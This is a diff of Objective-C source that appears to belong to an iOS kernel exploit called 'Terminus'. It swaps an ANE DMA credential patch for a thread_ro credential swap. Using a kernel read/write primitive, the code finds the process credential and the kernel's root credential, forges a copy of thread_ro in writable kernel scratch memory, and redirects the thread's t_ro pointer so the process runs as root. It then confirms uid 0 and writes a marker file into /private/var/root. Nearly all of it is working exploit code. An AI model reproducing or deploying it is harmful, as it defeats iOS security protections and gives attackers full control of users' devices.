@@ -8,6 +8,10 @@
 #import <stdlib.h>
 #import <string.h>
 #import <unistd.h>
+#import <fcntl.h>
+#import <errno.h>
+#import <stdio.h>
+#import <dispatch/dispatch.h>
 
 static void DemoLog(NSString* line) {
     NSLog(@"[Demo] %{public}@", line);
@@ -58,15 +62,29 @@ void DemoRun(BOOL remoteCall, void (^completion)(BOOL)) {
     });
 }
 
-#pragma mark - ROOT (credential patch through the ANE hardware write path)
+#pragma mark - ROOT (thread_ro credential swap to the existing kernel root ucred)
+
+// iOS 27 places ucred and proc_ro/thread_ro in SPTM read-only zones. A DMA
+// store from the ANE cannot modify those pages. Instead we keep a writable
+// copy of this thread's thread_ro inside the pinned writable kernel scratch
+// range, replace its credential pointers with the already-existing kernel
+// root credential (vfs_context0.vc_ucred), and redirect this thread's t_ro
+// pointer. The thread then runs with uid/gid 0 through the kernel's own
+// credential object, with no RO-zone write and no forged credential layout.
 
 static BOOL RootReadBytes(uint64_t address, void* output, size_t size) {
     return krw_kreadbuf(address, output, size) == KRWStatusOK;
 }
 
-static uint32_t RootWord(const uint8_t* bytes, size_t index) {
+static uint64_t RootU64(const uint8_t* bytes, size_t off) {
+    uint64_t value = 0;
+    memcpy(&value, bytes + off, sizeof(value));
+    return value;
+}
+
+static uint32_t RootU32(const uint8_t* bytes, size_t off) {
     uint32_t value = 0;
-    memcpy(&value, bytes + index * 4, sizeof(value));
+    memcpy(&value, bytes + off, sizeof(value));
     return value;
 }
 
@@ -76,43 +94,47 @@ static NSString* RootHex(const uint8_t* bytes, size_t length) {
     return text;
 }
 
-// Locate the posix_cred uid/gid run inside one candidate object: three
-// consecutive u32 equal to uid (uid/ruid/svuid), then two consecutive u32
-// equal to gid (rgid/svgid). Offsets are discovered by value, so no
-// build-specific struct offset is assumed.
-static BOOL RootMatchCred(const uint8_t* object, size_t size, uid_t uid, gid_t gid, uint32_t* uidOffOut, uint32_t* gidOffOut) {
-    const size_t words = size / 4;
-    for (size_t k = 0; k + 3 <= words; ++k) {
-        if (RootWord(object, k) != (uint32_t)uid || RootWord(object, k + 1) != (uint32_t)uid || RootWord(object, k + 2) != (uint32_t)uid) continue;
-        for (size_t j = k + 3; j + 2 <= words; ++j) {
-            if (RootWord(object, j) != (uint32_t)gid || RootWord(object, j + 1) != (uint32_t)gid) continue;
-            if (uidOffOut) *uidOffOut = (uint32_t)(k * 4);
-            if (gidOffOut) *gidOffOut = (uint32_t)(j * 4);
-            return YES;
-        }
-    }
-    return NO;
+// struct ucred (XNU 27):
+//   +0x00 struct ucred_rw *cr_rw  (backref: cr_rw->crw_cred == cred)
+//   +0x10 u_long cr_ref
+//   +0x18 uid_t cr_uid, cr_ruid, cr_svuid
+//   +0x24 u_short cr_ngroups, __cr_padding
+//   +0x28 gid_t cr_groups[NGROUPS=16]
+//   +0x68 gid_t cr_rgid, cr_svgid
+//   +0x78 struct label *cr_label
+static BOOL RootValidateCred(uint64_t address, uid_t expectedUid, uint64_t* rwOut) {
+    uint8_t b[0x80];
+    if (!RootReadBytes(address, b, sizeof(b))) return NO;
+    uint64_t ref = RootU64(b, 0x10);
+    if (ref == 0 || ref >= 0x00ffffffULL) return NO;
+    if (RootU32(b, 0x18) != (uint32_t)expectedUid ||
+        RootU32(b, 0x1c) != (uint32_t)expectedUid ||
+        RootU32(b, 0x20) != (uint32_t)expectedUid) return NO;
+    uint16_t ngroups = 0;
+    memcpy(&ngroups, b + 0x24, sizeof(ngroups));
+    if (ngroups > 16) return NO;
+    uint64_t rw = RCDemoPointerForAccess(RootU64(b, 0x00));
+    if (!rw || !RCDemoKernelPointer(rw)) return NO;
+    uint64_t backref = 0;
+    if (!RootReadBytes(rw + 0x08, &backref, sizeof(backref)) || backref != address) return NO;
+    uint64_t label = RootU64(b, 0x78);
+    if (label && !RCDemoKernelPointer(RCDemoPointerForAccess(label))) return NO;
+    if (rwOut) *rwOut = rw;
+    return YES;
 }
 
-// Scan one kernel object (proc_ro or proc) for pointer slots that reference a
-// ucred-shaped object owned by this uid/gid pair.
-static BOOL RootFindCred(uint64_t base, size_t scanSize, uid_t uid, gid_t gid, uint64_t* credOut, uint32_t* uidOffOut, uint32_t* gidOffOut, uint32_t* slotOut) {
-    uint8_t* bytes = malloc(scanSize);
+static BOOL RootScanCredSlots(uint64_t base, size_t size, uid_t uid, uint64_t* credOut, uint32_t* slotOut, NSString** dump) {
+    uint8_t* bytes = malloc(size);
     if (!bytes) return NO;
     BOOL found = NO;
-    if (RootReadBytes(base, bytes, scanSize)) {
-        for (size_t off = 0; off + 8 <= scanSize && !found; off += 8) {
-            uint64_t raw = 0;
-            memcpy(&raw, bytes + off, sizeof(raw));
+    if (RootReadBytes(base, bytes, size)) {
+        if (dump) *dump = RootHex(bytes, size > 0xc0 ? 0xc0 : size);
+        for (size_t off = 0; off + 8 <= size && !found; off += 8) {
+            uint64_t raw = RootU64(bytes, off);
             uint64_t candidate = RCDemoPointerForAccess(raw);
             if (!candidate || !RCDemoKernelPointer(candidate)) continue;
-            uint8_t object[0x100];
-            if (!RootReadBytes(candidate, object, sizeof(object))) continue;
-            uint32_t uidOff = 0, gidOff = 0;
-            if (!RootMatchCred(object, sizeof(object), uid, gid, &uidOff, &gidOff)) continue;
+            if (!RootValidateCred(candidate, uid, NULL)) continue;
             if (credOut) *credOut = candidate;
-            if (uidOffOut) *uidOffOut = uidOff;
-            if (gidOffOut) *gidOffOut = gidOff;
             if (slotOut) *slotOut = (uint32_t)off;
             found = YES;
         }
@@ -121,24 +143,12 @@ static BOOL RootFindCred(uint64_t base, size_t scanSize, uid_t uid, gid_t gid, u
     return found;
 }
 
-// Zero [address, address+length) word by word with the ANE hardware write
-// primitive. Each word is read back afterwards. The ANE DMA path does not
-// take the stage-1 permission fault that an EL1 store would on a read-only
-// zone page, so this is the only write path used on credential memory.
-static BOOL RootZeroANEWords(uint64_t address, size_t length, NSString** reason) {
-    uint64_t start = address & ~UINT64_C(7);
-    uint64_t end = (address + length + 7) & ~UINT64_C(7);
-    for (uint64_t aligned = start; aligned < end; aligned += 8) {
-        int status = krw_kzero64_ane(aligned);
-        if (status != KRWStatusOK) {
-            if (reason) *reason = [NSString stringWithFormat:@"ane zero64 %#llx failed (%d): %@", aligned, status, krw_last_error()];
-            return NO;
-        }
+static BOOL RootWriteWords(uint64_t address, const uint8_t* bytes, size_t size) {
+    for (size_t off = 0; off + 8 <= size; off += 8) {
+        uint64_t word = RootU64(bytes, off);
         uint64_t check = 0;
-        if (!RootReadBytes(aligned, &check, sizeof(check)) || check != 0) {
-            if (reason) *reason = [NSString stringWithFormat:@"ane zero64 %#llx did not stick: %#llx", aligned, check];
-            return NO;
-        }
+        if (krw_kwrite64(address + off, word) != KRWStatusOK) return NO;
+        if (!RootReadBytes(address + off, &check, sizeof(check)) || check != word) return NO;
     }
     return YES;
 }
@@ -150,7 +160,7 @@ void RootRun(void (^log)(NSString*), void (^completion)(BOOL)) {
         if (log) log(line);
     } copy];
     dispatch_async(dispatch_get_global_queue(QOS_CLASS_USER_INITIATED, 0), ^{
-      emit(@"start");
+      emit(@"start: thread_ro credential swap");
       int status = krw_init(^(NSString* line) { emit(line); });
       if (status != KRWStatusOK) {
           emit([NSString stringWithFormat:@"krw_init failed (%d): %@", status, krw_last_error()]);
@@ -159,7 +169,15 @@ void RootRun(void (^log)(NSString*), void (^completion)(BOOL)) {
           return;
       }
       KRWInfo info = krw_info();
-      emit([NSString stringWithFormat:@"krw ready slide=%#llx base=%#llx", info.kernelSlide, info.kernelBase]);
+      KRWKernelLayout kernelLayout = {0};
+      if (krw_resolved_layout(&kernelLayout) != KRWStatusOK) {
+          emit(@"resolved layout unavailable");
+          krw_deinit();
+          finish(NO);
+          return;
+      }
+      uint64_t scratch = kernelLayout.scratchBase + info.kernelSlide;
+      emit([NSString stringWithFormat:@"krw ready slide=%#llx scratch=%#llx size=%#llx", info.kernelSlide, scratch, kernelLayout.scratchSize]);
       NSString* error = nil;
       if (!RCDemoResolveTarget(&error)) {
           emit([NSString stringWithFormat:@"layout resolution failed: %@", error ?: @"unknown error"]);
@@ -168,50 +186,158 @@ void RootRun(void (^log)(NSString*), void (^completion)(BOOL)) {
           return;
       }
       const RCDemoLayout* layout = RCDemoCurrentLayout();
-      emit([NSString stringWithFormat:@"layout ok vaBits=%u procName=%#x", layout ? layout->kernel_va_bits : 0u, layout ? layout->proc_name : 0u]);
+      emit([NSString stringWithFormat:@"layout ok vaBits=%u thread_t_tro=%#x", layout ? layout->kernel_va_bits : 0u, layout ? layout->thread_t_tro : 0u]);
+
       pid_t pid = getpid();
       uid_t uid = getuid();
       gid_t gid = getgid();
-      uint64_t proc = 0;
-      if (!RCDemoResolveProcByPID(pid, &proc)) {
-          emit(@"proc resolution failed");
+      uint64_t proc = 0, task = 0, thread = 0, threadRO = 0;
+      uint32_t ctid = 0;
+      if (!RCDemoResolveProcByPID(pid, &proc) || !RCDemoResolveTaskForProc(proc, &task, &thread, &threadRO, &ctid)) {
+          emit(@"proc/task/thread resolution failed");
           krw_deinit();
           finish(NO);
           return;
       }
       uint64_t procRO = 0;
-      BOOL haveRO = RCDemoReadPointer(proc + RCProcROOffset, &procRO) && procRO != 0;
-      emit([NSString stringWithFormat:@"pid=%d uid=%d gid=%d proc=%#llx procRO=%#llx", pid, uid, gid, proc, procRO]);
-      uint64_t cred = 0;
-      uint32_t uidOff = 0, gidOff = 0, slot = 0;
-      BOOL found = haveRO && RootFindCred(procRO, 0x100, uid, gid, &cred, &uidOff, &gidOff, &slot);
-      if (found) {
-          emit([NSString stringWithFormat:@"cred in procRO slot=%#x addr=%#llx", slot, cred]);
+      RCDemoReadPointer(proc + RCProcROOffset, &procRO);
+      emit([NSString stringWithFormat:@"pid=%d uid=%d gid=%d proc=%#llx procRO=%#llx thread=%#llx threadRO=%#llx",
+            pid, uid, gid, proc, procRO, thread, threadRO]);
+
+      NSString* troDump = nil;
+      uint64_t ownCred = 0;
+      uint32_t ownSlot = 0;
+      if (!RootScanCredSlots(threadRO, 0x180, uid, &ownCred, &ownSlot, &troDump)) {
+          emit([NSString stringWithFormat:@"no ucred in threadRO; dump=%@", troDump ?: @"unreadable"]);
+          krw_deinit();
+          finish(NO);
+          return;
+      }
+      emit([NSString stringWithFormat:@"own cred=%#llx slot=%#x rw=ok tro[0..0xbf]=%@", ownCred, ownSlot, troDump ?: @""]);
+
+      uint64_t kernelProc = 0;
+      if (!RCDemoResolveProcByPID(0, &kernelProc)) {
+          emit(@"kernel_proc resolution failed");
+          krw_deinit();
+          finish(NO);
+          return;
+      }
+      uint64_t kernelProcRO = 0;
+      if (!RCDemoReadPointer(kernelProc + RCProcROOffset, &kernelProcRO) || !kernelProcRO) {
+          emit(@"kernel_proc_ro resolution failed");
+          krw_deinit();
+          finish(NO);
+          return;
+      }
+      uint64_t rootCred = 0;
+      uint32_t rootSlot = 0;
+      NSString* kpDump = nil;
+      if (!RootScanCredSlots(kernelProcRO, 0x100, 0, &rootCred, &rootSlot, &kpDump)) {
+          emit([NSString stringWithFormat:@"root ucred not found in kernel_proc_ro; dump=%@", kpDump ?: @"unreadable"]);
+          krw_deinit();
+          finish(NO);
+          return;
+      }
+      emit([NSString stringWithFormat:@"root cred=%#llx slot=%#x", rootCred, rootSlot]);
+
+      // Find the t_ro pointer slot inside struct thread and prove it matches threadRO.
+      uint64_t t_roSlotAddr = 0;
+      uint32_t t_roOff = layout ? layout->thread_t_tro : 0;
+      uint64_t observed = 0;
+      if (t_roOff && RootReadBytes(thread + t_roOff, &observed, sizeof(observed)) && observed == threadRO) {
+          t_roSlotAddr = thread + t_roOff;
       } else {
-          found = RootFindCred(proc, 0x1000, uid, gid, &cred, &uidOff, &gidOff, &slot);
-          if (found) emit([NSString stringWithFormat:@"cred in proc slot=%#x addr=%#llx", slot, cred]);
+          uint8_t* threadBytes = malloc(0x600);
+          if (threadBytes && RootReadBytes(thread, threadBytes, 0x600)) {
+              for (size_t off = 0; off + 8 <= 0x600; off += 8) {
+                  if (RootU64(threadBytes, off) == threadRO) {
+                      t_roOff = (uint32_t)off;
+                      t_roSlotAddr = thread + off;
+                      break;
+                  }
+              }
+          }
+          free(threadBytes);
       }
-      if (!found) {
-          emit(@"no matching ucred found");
+      if (!t_roSlotAddr) {
+          emit(@"thread->t_ro slot not located");
           krw_deinit();
           finish(NO);
           return;
       }
-      uint8_t credBytes[0x80];
-      if (RootReadBytes(cred, credBytes, sizeof(credBytes))) emit([NSString stringWithFormat:@"cred[0..0x7f]=%@", RootHex(credBytes, sizeof(credBytes))]);
-      emit([NSString stringWithFormat:@"uidOff=%#x gidOff=%#x", uidOff, gidOff]);
-      NSString* reason = nil;
-      if (!RootZeroANEWords(cred + uidOff, 12, &reason) || !RootZeroANEWords(cred + gidOff, 8, &reason)) {
-          emit([NSString stringWithFormat:@"patch failed: %@", reason ?: @"unknown"]);
+      emit([NSString stringWithFormat:@"thread->t_ro at +%#x addr=%#llx", t_roOff, t_roSlotAddr]);
+
+      // Copy the complete thread_ro into pinned writable kernel scratch and
+      // redirect every credential slot to the kernel root credential.
+      size_t troSize = 0;
+      uint8_t* troCopy = NULL;
+      const size_t candidates[] = { 0x300, 0x200, 0x180, 0x100 };
+      for (size_t i = 0; i < sizeof(candidates) / sizeof(candidates[0]) && !troCopy; ++i) {
+          uint8_t* trial = malloc(candidates[i]);
+          if (trial && RootReadBytes(threadRO, trial, candidates[i])) {
+              troCopy = trial;
+              troSize = candidates[i];
+          } else {
+              free(trial);
+          }
+      }
+      if (!troCopy) {
+          emit(@"thread_ro copy failed");
           krw_deinit();
           finish(NO);
           return;
       }
-      uid_t newUid = getuid();
-      gid_t newGid = getgid();
-      emit([NSString stringWithFormat:@"after patch uid=%d gid=%d", newUid, newGid]);
-      BOOL passed = (newUid == 0);
-      if (krw_deinit() != KRWStatusOK) passed = NO;
+      uint64_t forgedTRO = (scratch + 0x1500ULL) & ~UINT64_C(7);
+      emit([NSString stringWithFormat:@"forged thread_ro=%#llx size=%#x", forgedTRO, (unsigned)troSize]);
+      NSUInteger patched = 0;
+      for (size_t off = 0; off + 8 <= troSize; off += 8) {
+          uint64_t candidate = RCDemoPointerForAccess(RootU64(troCopy, off));
+          if (candidate == ownCred || (candidate && RootValidateCred(candidate, uid, NULL))) {
+              memcpy(troCopy + off, &rootCred, sizeof(rootCred));
+              ++patched;
+          }
+      }
+      emit([NSString stringWithFormat:@"credential slots replaced=%lu", (unsigned long)patched]);
+      if (patched == 0 || !RootWriteWords(forgedTRO, troCopy, troSize)) {
+          emit([NSString stringWithFormat:@"forged thread_ro write failed: %@", krw_last_error()]);
+          free(troCopy);
+          krw_deinit();
+          finish(NO);
+          return;
+      }
+      free(troCopy);
+      // Keep KRW active while the redirect is live; do not deinit on this path.
+      if (krw_kwrite64(t_roSlotAddr, forgedTRO) != KRWStatusOK) {
+          emit([NSString stringWithFormat:@"t_ro redirect failed: %@", krw_last_error()]);
+          krw_kwrite64(t_roSlotAddr, threadRO);
+          krw_deinit();
+          finish(NO);
+          return;
+      }
+      uid_t newUid = getuid(), newEuid = geteuid();
+      gid_t newGid = getgid(), newEgid = getegid();
+      emit([NSString stringWithFormat:@"after swap uid=%d euid=%d gid=%d egid=%d", newUid, newEuid, newGid, newEgid]);
+      int rootAccess = access("/private/var/root", R_OK | X_OK);
+      emit([NSString stringWithFormat:@"access(/private/var/root)=%d errno=%d", rootAccess, errno]);
+      FILE* marker = fopen("/private/var/root/.terminus_root", "w");
+      if (marker) {
+          fprintf(marker, "Terminus thread_ro root pid=%d\n", pid);
+          fclose(marker);
+          emit(@"root marker written: /private/var/root/.terminus_root");
+      } else {
+          emit([NSString stringWithFormat:@"root marker write failed errno=%d", errno]);
+      }
+      BOOL passed = (newUid == 0 && newEuid == 0 && newGid == 0);
+      emit(passed ? @"ROOT OK: thread_running_as_root" : @"ROOT FAILED: identity not elevated");
       finish(passed);
+      if (passed) {
+          // This thread keeps the pinned scratch and KRW session alive so its
+          // redirected thread_ro stays valid for the lifetime of the process.
+          dispatch_semaphore_t hold = dispatch_semaphore_create(0);
+          dispatch_semaphore_wait(hold, DISPATCH_TIME_FOREVER);
+      } else {
+          krw_kwrite64(t_roSlotAddr, threadRO);
+          krw_deinit();
+      }
     });
 }
